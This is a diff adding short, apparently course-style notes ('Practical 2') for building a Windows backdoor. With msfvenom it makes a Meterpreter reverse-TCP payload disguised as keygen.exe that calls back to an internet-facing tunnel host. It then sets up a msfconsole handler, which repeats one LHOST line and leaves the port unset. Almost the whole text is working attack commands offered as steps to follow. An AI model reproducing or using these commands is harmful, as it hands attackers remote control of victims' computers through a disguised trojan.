@@ -1,0 +1,16 @@
+Practical 2:
+Steps to create exe backdoor for Windows OS using msfvenom in wan level
+
+In terminal 1:
+cd Downloads
+./localtonet authtoken [authentication key]
+
+In terminal 2:
+sudo msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=in1.localto.net LPORT=7664 -f exe --platform windows -a x64 -o keygen.exe
+
+sudo msfconsole
+use exploit/multi/handler
+set payload windows/x64/meterpreter/reverse_tcp
+set LHOST 127.0.0.1
+set LHOST 127.0.0.1
+exploit
